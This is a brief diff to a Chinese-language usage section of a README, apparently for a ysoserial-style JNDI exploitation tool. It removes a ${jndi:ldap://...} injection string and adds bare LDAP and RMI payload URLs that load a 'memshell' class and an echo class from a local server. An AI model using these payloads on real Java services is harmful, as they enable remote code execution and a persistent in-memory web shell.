@@ -5,7 +5,11 @@
 # 使用说明
 
 ```
-${jndi:ldap://127.0.0.1:1389/ELProcessor/M-LF-~/.JYso/memshell.class}
+ldap://127.0.0.1:1389/ELProcessor/M-LF-~/.JYso/memshell.class
+```
+
+```
+rmi://127.0.0.1:1099/basic/M-LF-Echo.class
 ```
 
 + ysoserial
